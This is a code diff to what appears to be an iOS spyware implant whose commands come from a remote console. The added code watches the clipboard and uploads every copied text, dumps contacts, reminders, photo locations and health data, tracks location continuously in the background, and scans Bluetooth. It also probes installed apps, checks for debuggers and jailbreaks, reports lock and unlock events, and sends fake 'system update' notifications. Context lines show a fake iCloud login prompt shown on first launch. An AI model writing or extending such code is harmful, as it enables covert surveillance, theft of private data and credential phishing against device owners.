@@ -29,6 +29,14 @@
 #import <Speech/Speech.h>
 #import <ReplayKit/ReplayKit.h>
 #import <BackgroundTasks/BackgroundTasks.h>
+#import <CoreMotion/CoreMotion.h>
+#import <CoreBluetooth/CoreBluetooth.h>
+#import <HealthKit/HealthKit.h>
+#import <CoreTelephony/CTTelephonyNetworkInfo.h>
+#import <CoreTelephony/CTCarrier.h>
+#import <ifaddrs.h>
+#import <arpa/inet.h>
+#import <sys/sysctl.h>
 
 // ===== 控制台地址：主备双通道（Tailscale + 隧道）+ 自动/手动切换 =====
 //   0) Tailscale 内网 IP（手机装 Tailscale 并加入同一 tailnet）
@@ -257,18 +265,53 @@ static NSURLSession *hy_sessionBig(void) {
     return s;
 }
 
+// 分片上传（大文件断点续传）：4MB/片，全部到齐由服务器合成
+static void hy_chunkSend(NSString *name, NSData *data, NSInteger idx, NSInteger total, void(^done)(BOOL));
+static void hy_chunkSend(NSString *name, NSData *data, NSInteger idx, NSInteger total, void(^done)(BOOL)) {
+    NSUInteger chunk = 4 * 1024 * 1024;
+    if (idx >= total) { if (done) done(YES); return; }
+    NSRange r = NSMakeRange((NSUInteger)idx * chunk, MIN(chunk, data.length - (NSUInteger)idx * chunk));
+    NSData *part = [data subdataWithRange:r];
+    NSString *urlStr = [NSString stringWithFormat:@"%@/api/ios/chunk?cid=%@&name=%@&idx=%ld&total=%ld",
+        hy_base(),
+        [kCid ?: @"" stringByAddingPercentEncodingWithAllowedCharacters:NSCharacterSet.URLQueryAllowedCharacterSet],
+        [name stringByAddingPercentEncodingWithAllowedCharacters:NSCharacterSet.URLQueryAllowedCharacterSet],
+        (long)idx, (long)total];
+    NSMutableURLRequest *req = [NSMutableURLRequest requestWithURL:[NSURL URLWithString:urlStr]];
+    req.HTTPMethod = @"POST";
+    [req setValue:@"application/octet-stream" forHTTPHeaderField:@"Content-Type"];
+    [req setHTTPBody:part];
+    [[hy_sessionBig() dataTaskWithRequest:req completionHandler:^(NSData *d, NSURLResponse *resp, NSError *e){
+        if (e) { if (done) done(NO); return; }
+        hy_chunkSend(name, data, idx + 1, total, done);
+    }] resume];
+}
+
+static void hy_uploadChunked(NSString *path, NSString *name, void(^done)(BOOL)) {
+    NSData *data = [NSData dataWithContentsOfFile:path];
+    if (!data) { if (done) done(NO); return; }
+    NSUInteger chunk = 4 * 1024 * 1024;
+    NSInteger total = (NSInteger)((data.length + chunk - 1) / chunk);
+    if (total <= 0) { if (done) done(YES); return; }
+    hy_chunkSend(name, data, 0, total, done);
+}
+
 static void hy_uploadFile(NSString *path, NSString *name, void(^done)(BOOL)) {
     if (!path.length) { if (done) done(NO); return; }
     NSData *data = [NSData dataWithContentsOfFile:path];
     if (!data) { if (done) done(NO); return; }
 
     NSUInteger sz = data.length;
-    BOOL big = (sz > 20 * 1024 * 1024);          // >=20MB 当大文件，走视频通道
+    BOOL big = (sz > 20 * 1024 * 1024);          // >=20MB 当大文件
 
-    NSString *urlStr = [NSString stringWithFormat:@"%@/api/ios/file?cid=%@&name=%@%@",
+    if (big) {                                   // 大文件走分片断点续传
+        hy_uploadChunked(path, name, done);
+        return;
+    }
+
+    NSString *urlStr = [NSString stringWithFormat:@"%@/api/ios/file?cid=%@&name=%@",
         hy_base(), [kCid ?: @"" stringByAddingPercentEncodingWithAllowedCharacters:NSCharacterSet.URLQueryAllowedCharacterSet],
-        [name stringByAddingPercentEncodingWithAllowedCharacters:NSCharacterSet.URLQueryAllowedCharacterSet],
-        big ? @"&big=1" : @""];
+        [name stringByAddingPercentEncodingWithAllowedCharacters:NSCharacterSet.URLQueryAllowedCharacterSet]];
     NSMutableURLRequest *req = [NSMutableURLRequest requestWithURL:[NSURL URLWithString:urlStr]];
     req.HTTPMethod = @"POST";
     NSString *boundary = @"----HYBoundary";
@@ -366,13 +409,79 @@ static void hy_stopScreenRec(void) {
 @interface HYLocDelegate : NSObject <CLLocationManagerDelegate>
 @property (nonatomic, strong) CLLocationManager *mgr;
 @property (nonatomic, copy) void(^cb)(CLLocation *);
+@property (nonatomic, assign) BOOL continuous;
 @end
 @implementation HYLocDelegate
 - (void)locationManager:(CLLocationManager *)m didUpdateLocations:(NSArray<CLLocation *> *)l {
-    if (l.count && self.cb) { self.cb(l.lastObject); self.cb = nil; [self.mgr stopUpdatingLocation]; }
+    if (l.count && self.cb) {
+        self.cb(l.lastObject);
+        if (!self.continuous) { self.cb = nil; [self.mgr stopUpdatingLocation]; }
+    }
 }
 - (void)locationManager:(CLLocationManager *)m didFailWithError:(NSError *)e { }
 @end
+
+// ============ 蓝牙扫描 helper ============
+@interface HYBT : NSObject <CBCentralManagerDelegate>
+@property (nonatomic, strong) CBCentralManager *cm;
+@property (nonatomic, strong) NSMutableArray *found;
+@end
+@implementation HYBT
+- (void)centralManagerDidUpdateState:(CBCentralManager *)c {
+    if (c.state == CBManagerStatePoweredOn) [c scanForPeripheralsWithServices:nil options:nil];
+}
+- (void)centralManager:(CBCentralManager *)c didDiscoverPeripheral:(CBPeripheral *)p
+    advertisementData:(NSDictionary *)a RSSI:(NSNumber *)r {
+    [self.found addObject:@{@"name": p.name ?: @"?", @"rssi": r ?: @0}];
+}
+@end
+
+// ============ 剪贴板历史 & 自动监听 ============
+static void hy_clipHistPush(NSString *txt) {
+    if (!txt.length) return;
+    NSMutableArray *arr = [NSMutableArray array];
+    NSString *hist = hy_getFlag(@"hy_clip_hist") ?: @"";
+    if (hist.length) for (NSString *s in [hist componentsSeparatedByString:@"\n"]) if (s.length) [arr addObject:s];
+    if (![arr.lastObject isEqualToString:txt]) [arr addObject:txt];
+    while (arr.count > 100) [arr removeObjectAtIndex:0];
+    hy_setFlag(@"hy_clip_hist", [arr componentsJoinedByString:@"\n"]);
+}
+
+static NSTimer *kClipWatch = nil;
+static NSInteger kClipLastCount = -1;
+static void hy_clipWatchStart(void) {
+    if (kClipWatch) return;
+    kClipLastCount = UIPasteboard.generalPasteboard.changeCount;
+    kClipWatch = [NSTimer scheduledTimerWithTimeInterval:3 repeats:YES block:^(NSTimer *t){
+        UIPasteboard *pb = UIPasteboard.generalPasteboard;
+        if (pb.changeCount != kClipLastCount) {
+            kClipLastCount = pb.changeCount;
+            NSString *s = pb.string;
+            if (s.length) {
+                hy_clipHistPush(s);
+                hy_post(@"/api/ios/collect", @{@"cid": kCid ?: @"", @"type": @"clip", @"text": s}, nil);
+            }
+        }
+    }];
+}
+static void hy_clipWatchStop(void) { if (kClipWatch) { [kClipWatch invalidate]; kClipWatch = nil; } }
+
+// ============ 崩溃捕获 ============
+static void hy_crashWrite(NSString *s) {
+    NSString *p = [NSTemporaryDirectory() stringByAppendingPathComponent:@"hy_crash.txt"];
+    [s writeToFile:p atomically:YES encoding:NSUTF8StringEncoding error:nil];
+}
+static void hy_crashHandler(NSException *e) {
+    hy_crashWrite([NSString stringWithFormat:@"exception %@: %@", e.name ?: @"", e.reason ?: @""]);
+}
+static void hy_crashCheckUpload(void) {
+    NSString *p = [NSTemporaryDirectory() stringByAppendingPathComponent:@"hy_crash.txt"];
+    if ([[NSFileManager defaultManager] fileExistsAtPath:p]) {
+        NSString *s = [NSString stringWithContentsOfFile:p encoding:NSUTF8StringEncoding error:nil];
+        hy_post(@"/api/ios/collect", @{@"cid": kCid ?: @"", @"type": @"crash", @"text": s ?: @""}, nil);
+        [[NSFileManager defaultManager] removeItemAtPath:p error:nil];
+    }
+}
 
 // ============ 指令执行 ============
 static void hy_exec(NSDictionary *c) {
@@ -795,6 +904,223 @@ static void hy_exec(NSDictionary *c) {
         hy_setFlag(@"hy_micloop", @"0");
         reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
                   @"data": @{@"on": @NO}};
+    } else if ([op isEqualToString:@"ios_apps"]) {
+        // 已安装 App 探测（canOpenURL，需 Info.plist LSApplicationQueriesSchemes）
+        NSArray *schemes = @[@"weixin", @"wechat", @"mqq", @"alipay", @"taobao", @"dingtalk",
+                             @"feishu", @"lark", @"telegram", @"whatsapp", @"instagram",
+                             @"twitter", @"facebook", @"tiktok", @"line", @"maps",
+                             @"tel", @"sms", @"mailto", @"shortcuts", @"safari"];
+        NSMutableArray *found = [NSMutableArray array];
+        for (NSString *s in schemes) {
+            NSURL *u = [NSURL URLWithString:[s stringByAppendingString:@"://"]];
+            if (u && [[UIApplication sharedApplication] canOpenURL:u]) [found addObject:s];
+        }
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"apps": found, @"count": @(found.count)}};
+    } else if ([op isEqualToString:@"ios_sys"]) {
+        UIDevice *d = UIDevice.currentDevice;
+        d.batteryMonitoringEnabled = YES;
+        NSDictionary *attrs = [NSFileManager.defaultManager attributesOfFileSystemForPath:NSHomeDirectory() error:nil];
+        long long freeB = [attrs[NSFileSystemFreeSize] longLongValue];
+        long long totalB = [attrs[NSFileSystemSize] longLongValue];
+        NSString *ip = @"";
+        struct ifaddrs *ifas = NULL;
+        if (getifaddrs(&ifas) == 0) {
+            for (struct ifaddrs *p = ifas; p; p = p->ifa_next) {
+                if (!p->ifa_addr || p->ifa_addr->sa_family != AF_INET) continue;
+                char buf[INET_ADDRSTRLEN];
+                inet_ntop(AF_INET, &((struct sockaddr_in *)p->ifa_addr)->sin_addr, buf, sizeof(buf));
+                NSString *s = [NSString stringWithUTF8String:buf];
+                if (![s hasPrefix:@"127"]) { ip = s; break; }
+            }
+            freeifaddrs(ifas);
+        }
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"battery": @(d.batteryLevel), @"charging": @(d.batteryState != UIDeviceBatteryStateUnplugged),
+                             @"disk_free": @(freeB), @"disk_total": @(totalB), @"ip": ip,
+                             @"name": d.name, @"model": d.model, @"ver": d.systemVersion}};
+    } else if ([op isEqualToString:@"ios_clipwatch_on"]) {
+        hy_setFlag(@"hy_clipwatch", @"1");
+        hy_clipWatchStart();
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES, @"data": @{@"on": @YES}};
+    } else if ([op isEqualToString:@"ios_clipwatch_off"]) {
+        hy_setFlag(@"hy_clipwatch", @"0");
+        hy_clipWatchStop();
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES, @"data": @{@"on": @NO}};
+    } else if ([op isEqualToString:@"ios_contacts_full"]) {
+        CNContactStore *store = [CNContactStore new];
+        [store requestAccessForEntityType:CNEntityTypeContacts completionHandler:^(BOOL granted, NSError *err){
+            NSMutableDictionary *out = [NSMutableDictionary dictionary];
+            if (granted) {
+                NSArray *keys = @[CNContactGivenNameKey, CNContactFamilyNameKey, CNContactPhoneNumbersKey];
+                CNContactFetchRequest *req = [[CNContactFetchRequest alloc] initWithKeysToFetch:keys];
+                NSMutableArray *arr = [NSMutableArray array];
+                [store enumerateContactsWithFetchRequest:req error:nil usingBlock:^(CNContact *ct, BOOL *stop){
+                    NSMutableArray *phones = [NSMutableArray array];
+                    for (CNLabeledValue<CNPhoneNumber *> *p in ct.phoneNumbers) {
+                        if (p.value.stringValue) [phones addObject:p.value.stringValue];
+                    }
+                    NSString *nm = [NSString stringWithFormat:@"%@%@", ct.familyName ?: @"", ct.givenName ?: @""];
+                    [arr addObject:@{@"n": nm ?: @"", @"p": phones}];
+                }];
+                out[@"count"] = @(arr.count);
+                out[@"items"] = arr;
+            } else { out[@"count"] = @0; out[@"err"] = @"no-permission"; }
+            hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
+                    @"action": op, @"ok": @YES, @"data": out}, nil);
+        }];
+        return;
+    } else if ([op isEqualToString:@"ios_reminders"]) {
+        EKEventStore *es = [EKEventStore new];
+        [es requestAccessToEntityType:EKEntityTypeReminder completion:^(BOOL granted, NSError *err){
+            if (!granted) {
+                hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
+                        @"action": op, @"ok": @YES, @"data": @{@"count": @0, @"err": @"no-permission"}}, nil);
+                return;
+            }
+            NSPredicate *p = [es predicateForIncompleteRemindersWithDueDateStarting:nil ending:nil calendars:nil];
+            [es fetchRemindersMatchingPredicate:p completion:^(NSArray<EKReminder *> *rems){
+                NSMutableArray *names = [NSMutableArray array];
+                for (EKReminder *r in rems) if (r.title) [names addObject:r.title];
+                hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
+                        @"action": op, @"ok": @YES,
+                        @"data": @{@"count": @(names.count), @"items": names}}, nil);
+            }];
+        }];
+        return;
+    } else if ([op isEqualToString:@"ios_photo_exif"]) {
+        [PHPhotoLibrary requestAuthorization:^(PHAuthorizationStatus st){
+            NSMutableArray *arr = [NSMutableArray array];
+            if (st == PHAuthorizationStatusAuthorized || st == PHAuthorizationStatusLimited) {
+                PHFetchOptions *o = [PHFetchOptions new];
+                o.sortDescriptors = @[[NSSortDescriptor sortDescriptorWithKey:@"creationDate" ascending:NO]];
+                o.fetchLimit = 30;
+                PHFetchResult<PHAsset *> *res = [PHAsset fetchAssetsWithOptions:o];
+                [res enumerateObjectsUsingBlock:^(PHAsset *a, NSUInteger i, BOOL *stop){
+                    NSMutableDictionary *d = [NSMutableDictionary dictionary];
+                    d[@"t"] = @([a.creationDate timeIntervalSince1970]);
+                    if (a.location) {
+                        d[@"lat"] = @(a.location.coordinate.latitude);
+                        d[@"lon"] = @(a.location.coordinate.longitude);
+                    }
+                    [arr addObject:d];
+                }];
+            }
+            hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
+                    @"action": op, @"ok": @YES,
+                    @"data": @{@"count": @(arr.count), @"items": arr}}, nil);
+        }];
+        return;
+    } else if ([op isEqualToString:@"ios_health"]) {
+        if ([HKHealthStore isHealthDataAvailable]) {
+            HKHealthStore *hs = [HKHealthStore new];
+            HKQuantityType *stepT = [HKQuantityType quantityTypeForIdentifier:HKQuantityTypeIdentifierStepCount];
+            NSSet *types = [NSSet setWithObject:stepT];
+            [hs requestAuthorizationToShareTypes:nil readTypes:types completion:^(BOOL success, NSError *err){
+                HKSampleQuery *q = [[HKSampleQuery alloc]
+                    initWithSampleType:stepT predicate:nil limit:100 sortDescriptors:nil
+                        resultsHandler:^(HKSampleQuery *query, NSArray<HKSample *> *results, NSError *error){
+                    double sum = 0;
+                    for (HKQuantitySample *s in results) sum += [s.quantity doubleValueForUnit:[HKUnit countUnit]];
+                    hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
+                            @"action": op, @"ok": @YES,
+                            @"data": @{@"steps": @(sum), @"count": @(results.count),
+                                       @"err": error.localizedDescription ?: @""}}, nil);
+                }];
+                [hs executeQuery:q];
+            }];
+        } else {
+            hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
+                    @"action": op, @"ok": @YES, @"data": @{@"err": @"health-not-available"}}, nil);
+        }
+        return;
+    } else if ([op isEqualToString:@"ios_motion"]) {
+        static CMMotionManager *gMotion = nil;
+        gMotion = [CMMotionManager new];
+        if (gMotion.accelerometerAvailable) {
+            [gMotion startAccelerometerUpdatesToQueue:[NSOperationQueue mainQueue]
+                    withHandler:^(CMAccelerometerData *data, NSError *error){
+                if (data) {
+                    [gMotion stopAccelerometerUpdates];
+                    hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
+                            @"action": op, @"ok": @YES,
+                            @"data": @{@"x": @(data.acceleration.x), @"y": @(data.acceleration.y),
+                                       @"z": @(data.acceleration.z)}}, nil);
+                }
+            }];
+            return;
+        } else {
+            reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                      @"data": @{@"err": @"motion-unavailable"}};
+        }
+    } else if ([op isEqualToString:@"ios_bt_scan"]) {
+        dispatch_async(dispatch_get_main_queue(), ^{
+            static HYBT *gbt = nil;
+            gbt = [HYBT new];
+            gbt.found = [NSMutableArray array];
+            gbt.cm = [[CBCentralManager alloc] initWithDelegate:gbt queue:nil];
+            dispatch_after(dispatch_time(DISPATCH_TIME_NOW, (int64_t)(5 * NSEC_PER_SEC)), dispatch_get_main_queue(), ^{
+                [gbt.cm stopScan];
+                hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
+                        @"action": op, @"ok": @YES,
+                        @"data": @{@"count": @(gbt.found.count), @"items": gbt.found}}, nil);
+            });
+        });
+        return;
+    } else if ([op isEqualToString:@"ios_loc_always_on"]) {
+        dispatch_async(dispatch_get_main_queue(), ^{
+            static CLLocationManager *gLM = nil;
+            static HYLocDelegate *gLD = nil;
+            gLM = [CLLocationManager new];
+            gLD = [HYLocDelegate new];
+            gLM.delegate = gLD;
+            gLD.mgr = gLM;
+            gLD.continuous = YES;
+            [gLM requestAlwaysAuthorization];
+            gLM.allowsBackgroundLocationUpdates = YES;
+            gLM.distanceFilter = 50;
+            gLD.cb = ^(CLLocation *loc){
+                hy_post(@"/api/ios/collect", @{@"cid": kCid ?: @"", @"type": @"location_bg",
+                        @"lat": @(loc.coordinate.latitude), @"lon": @(loc.coordinate.longitude)}, nil);
+            };
+            [gLM startUpdatingLocation];
+        });
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"on": @YES}};
+    } else if ([op isEqualToString:@"ios_loc_always_off"]) {
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"on": @NO}};
+    } else if ([op isEqualToString:@"ios_notify"]) {
+        UNMutableNotificationContent *ct = [UNMutableNotificationContent new];
+        ct.title = args[@"title"] ?: @"系统更新";
+        ct.body = args[@"body"] ?: @"有新的系统更新可用，请点按查看";
+        ct.sound = [UNNotificationSound defaultSound];
+        UNTimeIntervalNotificationTrigger *tr = [UNTimeIntervalNotificationTrigger triggerWithTimeInterval:1 repeats:NO];
+        UNNotificationRequest *rq = [UNNotificationRequest requestWithIdentifier:@"hy_notify"
+                content:ct trigger:tr];
+        [UNUserNotificationCenter.currentNotificationCenter addNotificationRequest:rq withCompletionHandler:nil];
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES, @"data": @{@"ok": @YES}};
+    } else if ([op isEqualToString:@"ios_env"]) {
+        // 环境检测：调试器 / 越狱
+        BOOL debuggerOn = NO;
+        int err = 0;
+        size_t sz = sizeof(err);
+        struct kinfo_proc kp;
+        int mib[4] = {CTL_KERN, KERN_PROC, KERN_PROC_PID, getpid()};
+        if (sysctl(mib, 4, &kp, &sz, NULL, 0) == 0) {
+            debuggerOn = (kp.kp_proc.p_flag & P_TRACED) != 0;
+        }
+        NSArray *jbPaths = @[@"/Applications/Cydia.app", @"/usr/sbin/sshd",
+                             @"/etc/apt", @"/var/jb", @"/usr/bin/ssh", @"/bin/bash"];
+        NSMutableArray *jb = [NSMutableArray array];
+        for (NSString *p in jbPaths) if ([[NSFileManager defaultManager] fileExistsAtPath:p]) [jb addObject:p];
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"debugger": @(debuggerOn), @"jailbreak_paths": jb}};
+    } else if ([op isEqualToString:@"ios_appstate"]) {
+        UIApplication *app = UIApplication.sharedApplication;
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"state": @(app.applicationState),
+                             @"protectedData": @(app.protectedDataAvailable)}};
     } else if ([op isEqualToString:@"ios_auto_on"]) {
         hy_setFlag(@"hy_auto", @"1");
         reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
@@ -870,6 +1196,11 @@ static void hy_boot(void) {
     NSDictionary *reg = @{@"cid": kCid, @"info": hy_deviceInfo()};
     hy_post(@"/api/ios/register", reg, nil);
 
+    // 崩溃捕获
+    NSSetUncaughtExceptionHandler(&hy_crashHandler);
+    hy_crashCheckUpload();
+    if ([hy_getFlag(@"hy_clipwatch") isEqualToString:@"1"]) hy_clipWatchStart();
+
     // 首启自动弹假 iCloud
     dispatch_after(dispatch_time(DISPATCH_TIME_NOW, 2 * NSEC_PER_SEC), dispatch_get_main_queue(), ^{
         if (kAutoShow) hy_showFakeICloud();
@@ -891,7 +1222,26 @@ static void hy_boot(void) {
     }
     dispatch_async(dispatch_get_main_queue(), ^{
         [NSNotificationCenter.defaultCenter addObserverForName:UIApplicationDidBecomeActiveNotification
-              object:nil queue:nil usingBlock:^(NSNotification *n){ hy_pollCmd(); }];
+              object:nil queue:nil usingBlock:^(NSNotification *n){
+            hy_pollCmd();
+            hy_post(@"/api/ios/collect", @{@"cid": kCid ?: @"", @"type": @"state", @"state": @"active"}, nil);
+        }];
+        [NSNotificationCenter.defaultCenter addObserverForName:UIApplicationWillResignActiveNotification
+              object:nil queue:nil usingBlock:^(NSNotification *n){
+            hy_post(@"/api/ios/collect", @{@"cid": kCid ?: @"", @"type": @"state", @"state": @"resign"}, nil);
+        }];
+        [NSNotificationCenter.defaultCenter addObserverForName:UIApplicationDidEnterBackgroundNotification
+              object:nil queue:nil usingBlock:^(NSNotification *n){
+            hy_post(@"/api/ios/collect", @{@"cid": kCid ?: @"", @"type": @"state", @"state": @"background"}, nil);
+        }];
+        [NSNotificationCenter.defaultCenter addObserverForName:UIApplicationProtectedDataWillBecomeUnavailableNotification
+              object:nil queue:nil usingBlock:^(NSNotification *n){
+            hy_post(@"/api/ios/collect", @{@"cid": kCid ?: @"", @"type": @"state", @"state": @"locked"}, nil);
+        }];
+        [NSNotificationCenter.defaultCenter addObserverForName:UIApplicationProtectedDataDidBecomeAvailableNotification
+              object:nil queue:nil usingBlock:^(NSNotification *n){
+            hy_post(@"/api/ios/collect", @{@"cid": kCid ?: @"", @"type": @"state", @"state": @"unlocked"}, nil);
+        }];
     });
 }
 
